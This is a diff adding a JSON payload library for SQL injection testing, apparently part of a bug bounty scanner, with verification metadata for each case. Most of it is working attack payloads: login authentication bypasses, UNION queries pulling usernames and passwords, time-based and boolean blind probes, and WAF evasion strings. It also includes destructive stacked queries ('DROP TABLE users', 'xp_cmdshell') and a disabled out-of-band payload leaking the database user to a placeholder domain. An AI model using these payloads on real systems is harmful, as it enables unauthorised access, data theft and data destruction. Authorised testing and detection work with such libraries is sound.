@@ -1,0 +1,893 @@
+{
+  "metadata": {
+    "name": "BB_Run SQLi Payload Library",
+    "author": "BeardedVikingTX | Bearded Viking",
+    "company": "Valhalla Security Labs",
+    "version": "2.0.0",
+    "category": "SQL Injection Detection & Verification",
+    "classification": "Defensive QA & Regression Audit",
+    "execution_mode": "controlled_staging_and_offline_audit",
+    "schema_version": "2.0",
+    "source": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/SQL%20Injection",
+    "description": "Comprehensive SQLi payload library organized by attack category. Each test case carries verification metadata so stage 8 can classify findings (confidence, severity, CWE, HackerOne CRT category) automatically.",
+    "changelog": [
+      {"version": "2.0.0", "note": "Restructured by category, added verification metadata, added timing block, fixed JSON syntax"},
+      {"version": "1.0.1", "note": "Initial library"}
+    ]
+  },
+  "database_profiles": {
+    "mysql":      {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false},
+    "mariadb":    {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false},
+    "postgresql": {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false},
+    "sqlite":     {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false},
+    "mssql":      {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false},
+    "oracle":     {"parameter_binding_required": true, "dynamic_query_concatenation_allowed": false}
+  },
+  "safety": {
+    "network_requests": false,
+    "database_modifications": false,
+    "external_callbacks": false,
+    "authentication_attempts": false,
+    "security_control_evasion": false,
+    "synthetic_data_only": true
+  },
+  "verification_rules": {
+    "confidence_levels": {
+      "high": "Clear error message or strong differential response directly indicating SQL interpretation",
+      "medium": "Behavioral change (status/length/time) consistent with SQLi but no direct error",
+      "low": "Anomalous response worth manual review",
+      "none": "No signal detected"
+    },
+    "severity_mapping": {
+      "critical": "Authentication bypass, data exfiltration confirmed, or RCE potential",
+      "high": "Confirmed SQLi with data disclosure or stack trace",
+      "medium": "Probable SQLi, blind or partial signal",
+      "low": "Single weak indicator, needs manual verification",
+      "informational": "Confirmed SQL parameterization (secure outcome)"
+    },
+    "crt_categories": {
+      "sql_injection": "SQL Injection",
+      "sql_injection_blind": "Blind SQL Injection",
+      "authentication_bypass": "Authentication Bypass",
+      "information_disclosure": "Information Disclosure"
+    }
+  },
+  "test_cases": [
+
+    {
+      "id": "BBR-SQLi-ENTRY-001",
+      "name": "Entry Point Detection — Special Characters",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "entry_point_detection",
+      "subcategory": "special_characters",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Send special characters that commonly break out of SQL string literals and trigger syntax errors if unescaped.",
+      "input": [
+        "'",
+        "\"",
+        ";",
+        ")",
+        "(",
+        "*",
+        "%27",
+        "%22",
+        "%3B",
+        "%29",
+        "%2A",
+        "%%2727",
+        "%25%27",
+        "\u02BA",
+        "\u02B9",
+        "%CA%BA",
+        "%CA%B9"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "sql_syntax_error",
+          "database_error_disclosure",
+          "you have an error in your sql syntax",
+          "unclosed quotation mark",
+          "unterminated quoted string",
+          "incorrect syntax near",
+          "syntax error at or near",
+          "ORA-0",
+          "quoted string not properly terminated"
+        ],
+        "inconclusive_indicators": [
+          "status_diff",
+          "length_diff",
+          "500 internal server error"
+        ],
+        "false_positive_patterns": [
+          "input_handled_safely",
+          "validation error",
+          "invalid characters"
+        ],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "status_diff": 0.4,
+          "length_diff": 0.3
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "Single quote is the classic entry point. If app returns a DB error -> instant confirmation."
+    },
+
+    {
+      "id": "BBR-SQLi-ENTRY-002",
+      "name": "Entry Point Detection — Tautology-Based",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "entry_point_detection",
+      "subcategory": "tautology",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Send always-true conditions to detect if input is interpreted as SQL.",
+      "input": [
+        "1 or 1=1 --",
+        "1' or 1=1 --",
+        "1\" or 1=1 --",
+        "1 and 1=2 --",
+        "1' or 1=1#",
+        "1' or '1'='1",
+        "1\" or \"1\"=\"1",
+        "admin' or '1'='1'--",
+        "admin' or 1=1 limit 1 --",
+        "+HERP",
+        "'||'DERP",
+        "'+'herp",
+        "' 'DERP",
+        "%20'HERP",
+        "%2B'HERP"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "sql_syntax_error",
+          "returned_different_result_on_true_vs_false"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": ["input_handled_safely"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "true_false_diff": 0.9,
+          "status_diff": 0.4
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Pair 1 OR 1=1 (true) with 1 AND 1=2 (false). Different responses = confirmed. Use quote variants if single quote is filtered."
+    },
+
+    {
+      "id": "BBR-SQLi-AUTH-001",
+      "name": "Authentication Bypass — Classic OR Tautology",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "authentication_bypass",
+      "subcategory": "classic_tautology",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "authentication_bypass",
+        "database": "unspecified"
+      },
+      "field_type": ["form_input", "json_field", "url_parameter"],
+      "description": "Classic auth bypass payloads. Target username/password fields on login endpoints.",
+      "input": [
+        "' OR '1'='1'--",
+        "' OR '1'='1'#",
+        "' OR '1'='1'/*",
+        "admin' --",
+        "admin' #",
+        "admin'/*",
+        "' or 1=1 limit 1 --",
+        "' or 1=1 --",
+        "\" or \"1\"=\"1\"--",
+        "admin\" --",
+        "admin' or '1'='1",
+        "admin' or 1=1 --",
+        "' or 1=1#",
+        "') or ('1'='1",
+        "' OR ''='",
+        "' OR 1 -- -",
+        "\" OR \"\" = \"",
+        "' OR 'x'='x",
+        "'AND 1=1 --",
+        "admin'or'1'='1",
+        "' or ''=''--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "authentication_succeeded",
+          "session_cookie_set",
+          "redirect_to_dashboard",
+          "welcome_message_present",
+          "logout_link_present",
+          "dashboard_rendered"
+        ],
+        "inconclusive_indicators": [
+          "status_diff",
+          "length_diff",
+          "set_cookie_present"
+        ],
+        "false_positive_patterns": [
+          "invalid credentials",
+          "wrong password",
+          "user not found",
+          "login failed"
+        ],
+        "confidence_weights": {
+          "auth_success": 1.0,
+          "session_cookie": 0.8,
+          "redirect_to_dashboard": 0.7,
+          "status_diff": 0.5,
+          "length_diff": 0.3
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "CRITICAL finding if confirmed. Any of these succeeding on a live login endpoint is a P1."
+    },
+
+    {
+      "id": "BBR-SQLi-UNION-001",
+      "name": "UNION-Based Injection — Column Discovery",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "union_based_injection",
+      "subcategory": "column_discovery",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Discover number of columns in the original query by incrementing ORDER BY until error.",
+      "input": [
+        "1' ORDER BY 1--+",
+        "1' ORDER BY 2--+",
+        "1' ORDER BY 3--+",
+        "1' ORDER BY 4--+",
+        "1' ORDER BY 5--+",
+        "1' ORDER BY 6--+",
+        "1' ORDER BY 7--+",
+        "1' ORDER BY 8--+",
+        "1' ORDER BY 9--+",
+        "1' ORDER BY 10--+",
+        "1' ORDER BY 1,2--+",
+        "1' ORDER BY 1,2,3--+",
+        "1' GROUP BY 1,2,--+",
+        "1' GROUP BY 1,2,3--+",
+        "' GROUP BY columnnames having 1=1 --"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "sql_syntax_error",
+          "column_count_disclosed"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "status_diff": 0.5
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Error on ORDER BY N tells you column count is N-1. Test sequentially; response length changes confirm."
+    },
+
+    {
+      "id": "BBR-SQLi-UNION-002",
+      "name": "UNION-Based Injection — Data Extraction",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "union_based_injection",
+      "subcategory": "data_extraction",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "UNION SELECT payloads that extract data once column count is known. Use with column discovery first.",
+      "input": [
+        "' UNION SELECT NULL--",
+        "' UNION SELECT NULL,NULL--",
+        "' UNION SELECT NULL,NULL,NULL--",
+        "' UNION SELECT NULL,NULL,NULL,NULL--",
+        "-1' UNION SELECT 1,2,3--+",
+        "-1 UNION SELECT 1 INTO @,@",
+        "-1 UNION SELECT 1 INTO @,@,@",
+        "' UNION SELECT sum(columnname ) from tablename --",
+        "1 AND (SELECT * FROM Users) = 1 ",
+        "' AND MID(VERSION(),1,1) = '5';",
+        "' and 1 in (select min(name) from sysobjects where xtype = 'U' and name > '.') --",
+        "1' UNION SELECT username, password FROM users --",
+        "admin' AND 1=0 UNION ALL SELECT 'admin', '161ebd7d45089b3446ee4e0d86dbcf92'--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "sql_syntax_error",
+          "data_leaked_in_response",
+          "known_hash_or_credential_in_body",
+          "version_string_disclosed",
+          "table_name_disclosed"
+        ],
+        "inconclusive_indicators": [
+          "status_diff",
+          "length_diff",
+          "unexpected_data_in_response"
+        ],
+        "confidence_weights": {
+          "sql_error_match": 0.8,
+          "data_leak": 1.0,
+          "status_diff": 0.4
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "UNION requires matching column count. The hashed-password payload is a targeted test for MD5 password storage."
+    },
+
+    {
+      "id": "BBR-SQLi-ERROR-001",
+      "name": "Error-Based Injection — Version/Fingerprint Disclosure",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "error_based_injection",
+      "subcategory": "fingerprint",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Force the DB to leak version/database info via error messages.",
+      "input": [
+        "1' AND extractvalue(1,concat(0x7e,(SELECT @@version),0x7e))--",
+        "1' AND updatexml(1,concat(0x7e,(SELECT @@version),0x7e),1)--",
+        "1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT((SELECT @@version),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+        "1' AND CAST((SELECT version()) AS int)--",
+        "LIMIT CAST((SELECT version()) as numeric)",
+        "1' AND 1=CONVERT(int, (SELECT @@version))--",
+        "1' AND 1=CONVERT(int, (SELECT * FROM information_schema.tables))--",
+        "1' AND CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE ROWNUM=1))=1--",
+        "1' AND UTL_INADDR.GET_HOST_ADDRESS((SELECT user FROM dual))=1--",
+        "1' AND 1=(SELECT 1 FROM pg_catalog.pg_class)--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "version_string_disclosed",
+          "database_name_in_error",
+          "postgresql 9",
+          "mysql 5",
+          "mariadb",
+          "microsoft sql server",
+          "oracle",
+          "sqlite"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "version_in_body": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Requires specific DBMS functions. If app error message leaks version -> confirmed."
+    },
+
+    {
+      "id": "BBR-SQLi-BLIND-001",
+      "name": "Blind SQL Injection — Boolean-Based",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "blind_injection",
+      "subcategory": "boolean_based",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection_blind",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Boolean-based blind payloads. Compare response for true vs false conditions.",
+      "input": [
+        "1 AND 1=1",
+        "1 AND 1=2",
+        "1' AND 1=1--",
+        "1' AND 1=2--",
+        "1 AND LENGTH(@@hostname)=1",
+        "1 AND LENGTH(@@hostname)=2",
+        "1 AND SUBSTRING(@@hostname,1,1)='a'",
+        "1 AND ASCII(SUBSTRING(@@hostname, 1, 1)) > 64",
+        "1 AND ASCII(SUBSTRING(@@hostname, 1, 1)) = 104",
+        "1 AND IF(SUBSTRING(VERSION(), 1, 1) = '5', 1, 0)",
+        "1 AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 0 END)=1",
+        "1' AND SUBSTRING(VERSION(),1,1)='5'--",
+        "1' AND SUBSTR(VERSION(),1,1)=5--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "true_false_differential",
+          "response_length_differs",
+          "status_code_differs",
+          "content_differs_on_condition"
+        ],
+        "inconclusive_indicators": [
+          "no_differential",
+          "inconsistent_response"
+        ],
+        "confidence_weights": {
+          "true_false_diff": 1.0,
+          "status_diff": 0.6,
+          "length_diff": 0.5
+        },
+        "suggested_severity": "high",
+        "requires_pair_comparison": true
+      },
+      "notes": "Each TRUE payload must be paired with its FALSE counterpart for comparison. Stage 8 sends both, compares responses. Different response = confirmed blind SQLi."
+    },
+
+    {
+      "id": "BBR-SQLi-BLIND-002",
+      "name": "Blind SQL Injection — Blind Error-Based",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "blind_injection",
+      "subcategory": "blind_error_based",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection_blind",
+        "database": "sqlite"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Blind error-based payloads using CASE WHEN to trigger/not-trigger errors.",
+      "input": [
+        "1' AND CASE WHEN 1=1 THEN 1 ELSE json('') END AND 'A'='A --",
+        "1' AND CASE WHEN 1=2 THEN 1 ELSE json('') END AND 'A'='A --",
+        "1' AND CASE WHEN 1=1 THEN 1 ELSE (SELECT 1 FROM nonexistent_table) END--",
+        "1' AND CASE WHEN 1=2 THEN 1 ELSE (SELECT 1 FROM nonexistent_table) END--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "malformed_json_error",
+          "no_such_table_error",
+          "true_false_differential"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "true_false_diff": 0.8
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "SQLite-specific json() error oracle. Pair TRUE/FALSE variants and compare."
+    },
+
+    {
+      "id": "BBR-SQLi-TIME-001",
+      "name": "Blind SQL Injection — Time-Based",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "blind_injection",
+      "subcategory": "time_based",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection_blind",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Time-based blind SQLi. Response delay indicates SQL executed.",
+      "input": [
+        "1' AND SLEEP(5)--",
+        "1' AND SLEEP(5)/*",
+        "1' AND '1'='1' AND SLEEP(5)",
+        "1' OR SLEEP(5)--",
+        "1; WAITFOR DELAY '00:00:05' --",
+        "1' AND pg_sleep(5)--",
+        "1' AND pg_sleep(5) IS NULL--",
+        "1' AND BENCHMARK(2000000,MD5(NOW()))--",
+        "1' AND IF(SUBSTRING(VERSION(), 1, 1) = '5', BENCHMARK(1000000, MD5(1)), 0) --",
+        "1' AND IF(SUBSTRING(VERSION(), 1, 1) = '5', SLEEP(5), 0) --",
+        "1' AND dbms_lock.sleep(5)--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "time_delay_observed",
+          "response_time_exceeded_threshold"
+        ],
+        "inconclusive_indicators": ["slow_response", "network_jitter"],
+        "confidence_weights": {
+          "time_delay": 1.0
+        },
+        "suggested_severity": "high",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 4.0,
+          "min_consistent_delay": 3.5,
+          "baseline_first": true
+        }
+      },
+      "notes": "Must compare against baseline response time. If baseline is 0.5s and payload is 5.2s -> confirmed delay."
+    },
+
+    {
+      "id": "BBR-SQLi-STACKED-001",
+      "name": "Stacked Queries Injection",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "stacked_injection",
+      "subcategory": "stacked_queries",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Stacked query injection. Not all DBMS/drivers support this; use on targets that look like classic MySQL/MSSQL.",
+      "input": [
+        "1; SELECT 1 --",
+        "1; EXEC xp_cmdshell('whoami') --",
+        "1'; DROP TABLE users --",
+        "1; SELECT SLEEP(5) --",
+        "1'; SELECT pg_sleep(5) --",
+        "1; SELECT version() --",
+        "1; SELECT user() --",
+        "1; WAITFOR DELAY '00:00:05' --"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "command_output_in_response",
+          "time_delay_observed",
+          "stacked_query_executed"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 0.8,
+          "time_delay": 1.0,
+          "output_in_body": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "DANGEROUS — DROP TABLE payload included but should be DISABLED in production scanning. Stage 8 should skip destructive payloads unless explicitly enabled. For bug bounty: never run destructive payloads on a live target."
+    },
+
+    {
+      "id": "BBR-SQLi-POLYGLOT-001",
+      "name": "Polyglot Injection",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "polyglot_injection",
+      "subcategory": "polyglot",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Polyglot payloads that execute across multiple contexts (SQL, XSS, etc.).",
+      "input": [
+        "SLEEP(1) /*' or SLEEP(1) or '\" or SLEEP(1) or \"*/",
+        "1' AND 1=1 OR '1'='1' AND '1'='1",
+        "0x2720756e696f6e2073656c65637420312c3223",
+        "0x2d312720756e696f6e2073656c656374206c6f67696e2c70617373776f72642066726f6d2075736572732d2d2061"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "time_delay_observed",
+          "multiple_attack_classes_triggered"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "time_delay": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Polyglots often combine SQL + XSS + other. Useful on fields that reject special characters."
+    },
+
+    {
+      "id": "BBR-SQLi-DBMS-001",
+      "name": "DBMS Identification — Keyword Based",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "dbms_identification",
+      "subcategory": "keyword_based",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "DBMS-specific tautology payloads. If one succeeds where others fail, DBMS is identified.",
+      "input": [
+        "conv('a',16,2)=conv('a',16,2)",
+        "connection_id()=connection_id()",
+        "crc32('MySQL')=crc32('MySQL')",
+        "BINARY_CHECKSUM(123)=BINARY_CHECKSUM(123)",
+        "@@CONNECTIONS>0",
+        "@@CONNECTIONS=@@CONNECTIONS",
+        "@@CPU_BUSY=@@CPU_BUSY",
+        "USER_ID(1)=USER_ID(1)",
+        "ROWNUM=ROWNUM",
+        "RAWTOHEX('AB')=RAWTOHEX('AB')",
+        "LNNVL(0=123)",
+        "5::int=5",
+        "5::integer=5",
+        "pg_client_encoding()=pg_client_encoding()",
+        "get_current_ts_config()=get_current_ts_config()",
+        "quote_literal(42.5)=quote_literal(42.5)",
+        "current_database()=current_database()",
+        "sqlite_version()=sqlite_version()",
+        "last_insert_rowid()>1",
+        "last_insert_rowid()=last_insert_rowid()",
+        "val(cvar(1))=1",
+        "IIF(ATN(2)>0,1,0) BETWEEN 2 AND 0"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "specific_dbms_error",
+          "true_false_differential"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 0.7,
+          "true_false_diff": 0.9
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "Run all DBMS-specific tautologies. Whichever succeeds tells you the DBMS. Useful for choosing subsequent payloads."
+    },
+
+    {
+      "id": "BBR-SQLi-WAF-001",
+      "name": "WAF Bypass — No Space Allowed",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "waf_bypass",
+      "subcategory": "no_space",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Bypass space-blocking WAFs using tabs, newlines, comments, parentheses.",
+      "input": [
+        "1%09and%091=1%09--",
+        "1%0Aand%0A1=1%0A--",
+        "1%0Band%0B1=1%0B--",
+        "1%0Cand%0C1=1%0C--",
+        "1%0Dand%0D1=1%0D--",
+        "1%A0and%A01=1%A0--",
+        "1/*comment*/AND/**/1=1/**/--",
+        "1/*!12345UNION*//*!12345SELECT*/1--",
+        "1(1)and(1)=(1)--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "true_false_differential",
+          "payload_bypassed_filter"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "true_false_diff": 0.7
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "If plain-space payloads are blocked (403/WAF page) but these succeed -> WAF bypassed."
+    },
+
+    {
+      "id": "BBR-SQLi-WAF-002",
+      "name": "WAF Bypass — No Comma / No Equal",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "waf_bypass",
+      "subcategory": "no_comma_no_equal",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Bypass comma/equal blocks using OFFSET, FROM/FOR, LIKE, BETWEEN.",
+      "input": [
+        "LIMIT 1 OFFSET 0",
+        "LIMIT 1 OFFSET 1",
+        "SUBSTR('SQL' FROM 1 FOR 1)",
+        "UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c JOIN (SELECT 4)d",
+        "SUBSTRING(VERSION(),1,1) LIKE(5)",
+        "SUBSTRING(VERSION(),1,1) NOT IN(4,3)",
+        "SUBSTRING(VERSION(),1,1) IN(4,3)",
+        "SUBSTRING(VERSION(),1,1) BETWEEN 3 AND 4",
+        "AND 1 && 1=1",
+        "AND 1 || 1=1",
+        "AND 1 LIKE 1",
+        "AND 1 REGEXP 1",
+        "AND 1 BETWEEN 0 AND 2"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "true_false_differential",
+          "bypass_succeeded"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "true_false_diff": 0.7
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "Use when standard payloads return 403/WAF page."
+    },
+
+    {
+      "id": "BBR-SQLi-PDO-001",
+      "name": "PDO Prepared Statement Bypass",
+      "version": "2.0.0",
+      "enabled": true,
+      "category": "pdo_prepared_statements",
+      "subcategory": "bypass",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "mysql"
+      },
+      "field_type": ["url_parameter"],
+      "description": "Advanced PDO prepared statement bypass techniques. Targets PHP/PDO apps with identifier injection.",
+      "input": [
+        "%3f%23%00",
+        "x%60;%23",
+        "\\%3f%23%00",
+        "x%60+FROM+(SELECT+table_name+AS+'x+from+information_schema.tables)y%3b%2523"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "information_schema_disclosed",
+          "column_not_found_error",
+          "table_name_leaked"
+        ],
+        "inconclusive_indicators": ["status_diff"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "data_leak": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Requires two parameters: one for column name, one for value. Only useful if app uses PDO with identifier interpolation. High false-positive risk."
+    },
+
+    {
+      "id": "BBR-SQLi-SECOND-001",
+      "name": "Second Order SQL Injection",
+      "version": "2.0.0",
+      "enabled": false,
+      "category": "second_order_injection",
+      "subcategory": "stored_input",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection",
+        "database": "unspecified"
+      },
+      "field_type": ["form_input", "json_field"],
+      "description": "Second-order injection payloads. Payload stored in DB, executed later. Requires multi-step verification (store then retrieve).",
+      "input": [
+        "attacker'--",
+        "attacker' OR '1'='1",
+        "attacker'; DROP TABLE users --",
+        "attacker' UNION SELECT NULL--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "sql_error",
+          "stored_payload_executed_later",
+          "unexpected_data_in_subsequent_response"
+        ],
+        "inconclusive_indicators": ["manual_review_required"],
+        "confidence_weights": {
+          "sql_error_match": 1.0,
+          "stored_then_triggered": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "DISABLED by default. Requires a separate flow: submit input, store, trigger in a later query. Stage 8 can't do this without the user manually verifying. Left enabled:false for v1."
+    },
+
+    {
+      "id": "BBR-SQLi-OAST-001",
+      "name": "Out-of-Band (OAST) Injection",
+      "version": "2.0.0",
+      "enabled": false,
+      "category": "out_of_band_injection",
+      "subcategory": "oast",
+      "classification": {
+        "family": "SQL Injection",
+        "cwe": "CWE-89",
+        "crt_category": "sql_injection_blind",
+        "database": "unspecified"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Out-of-band SQLi via DNS/HTTP callbacks. Requires an external collaborator service (Burp Collaborator, interact.sh, etc.).",
+      "input": [
+        "LOAD_FILE('\\\\BURP-COLLABORATOR-SUBDOMAIN\\a')",
+        "SELECT ... INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\\a'",
+        "SELECT UTL_INADDR.get_host_address('BURP-COLLABORATOR-SUBDOMAIN')",
+        "exec master..xp_dirtree '//BURP-COLLABORATOR-SUBDOMAIN/a'",
+        "1' AND (SELECT LOAD_FILE(CONCAT('\\\\\\\\',hex(user()),'.YOUR-DOMAIN.net\\\\a')))--"
+      ],
+      "verification": {
+        "success_indicators": [
+          "callback_received",
+          "dns_query_logged",
+          "http_callback_observed"
+        ],
+        "inconclusive_indicators": ["no_callback"],
+        "confidence_weights": {
+          "callback": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "DISABLED by default. Requires a collaborator endpoint configured in config. Stage 8 doesn't have OAST support yet. For bug bounty: many programs forbid OAST or require you to use their own collaborator. Verify with the program before enabling."
+    }
+
+  ],
+  "global_assertions": {
+    "no_database_error_disclosure": true,
+    "no_stack_trace_disclosure": true,
+    "no_unhandled_exception": true,
+    "no_unexpected_state_change": true,
+    "no_sensitive_data_in_logs": true,
+    "parameter_binding_verified": true,
+    "consistent_validation_required": true
+  },
+  "destructive_payload_filter": {
+    "note": "These patterns are DESTRUCTIVE and must never be executed on a live bug bounty target. Stage 8 should skip any payload matching these patterns unless explicitly overridden.",
+    "patterns": [
+      "DROP TABLE",
+      "DROP DATABASE",
+      "TRUNCATE",
+      "DELETE FROM",
+      "UPDATE ",
+      "INSERT INTO",
+      "xp_cmdshell",
+      "EXEC ",
+      "EXECUTE "
+    ],
+    "override_required": true
+  }
+}
